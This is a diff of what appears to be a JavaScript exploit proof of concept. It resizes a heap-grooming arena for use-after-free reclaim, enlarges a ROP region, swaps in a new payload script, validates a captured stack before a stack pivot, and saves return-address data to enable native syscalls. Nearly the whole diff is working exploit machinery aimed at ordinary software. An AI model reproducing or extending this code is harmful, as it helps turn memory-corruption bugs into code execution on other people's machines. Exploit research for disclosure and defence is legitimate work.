@@ -1,5 +1,5 @@
 //#region map
-const STAGE_SIZE = 0x20000;
+const STAGE_SIZE = 0x40000;  // 0x20000->0x40000 (2026-12-09): all STAGE_ offsets are <0x10000; heap = STAGE_SIZE-0x10000, so this doubles the arena (64KB->192KB) to fit hundreds of EXTRADRAW reclaim pops (drain the per-CPU alloc bucket to force the free<->alloc swap that brings freed O). Font fixture is tiny; the rest is zero pad.
 const STAGE_K = 0x300;
 const STAGE_MARK = 0x280;
 const STAGE_MARK_STRIDE = 0x20;
@@ -7,7 +7,7 @@ const CAPTURE_MARK = STAGE_MARK + 2 * STAGE_MARK_STRIDE;
 const STAGE_NONCE = 0x2d0;
 const STAGE_READ_TEST = 0x8000;
 const READ_CHUNK_SIZE = 0x100;
-const RESULT_OFF = 0xc000;
+const RESULT_OFF = 0x14000;   // raised from 0xc000 (ROP region expanded to 0x13c00); heap now starts 0x18000
 //#endregion
 
 //#region state
@@ -279,7 +279,7 @@ async function boot_native_stage(handoff) {
   graph_snapshot = null;
 
   try {
-    await load_script(`src/poc/payload.js?v=${Date.now()}`);
+    await load_script(`src/poc/dce_cap62.js?v=${Date.now()}`);
 
     const module = read_client_module();
 
@@ -371,6 +371,10 @@ async function boot_native_stage(handoff) {
         if (!h0 || h0 >= 0x80000000 || l0 & 7 || !h1 || h1 >= 0x80000000 || l1 & 7 || c0 !== c1)
           throw new Error('STACK_UNSTABLE_PRE_PIVOT_' + (c1 - c0));
         if (c1 >= stage.backing && c1 < stage.backing + STAGE_SIZE) throw new Error('STACK_CAPTURE_INVALID');
+        // Save c1 + its saved return for poc_main: forced_slot + restore for imperative native_syscall
+        stage_write64(stage_view, 0x3F00, c1);
+        const c1_saved_ret = read_qword(read_memory(c1, 8, 'C1_SAVE'), 0);
+        stage_write64(stage_view, 0x3F08, c1_saved_ret);
         const calls = [{ rax: SYSCALL.getpid, address: targets.syscall_wrapper, args: [] }];
         try {
           const plan = typeof poc_run === 'function' ? poc_run() : null;
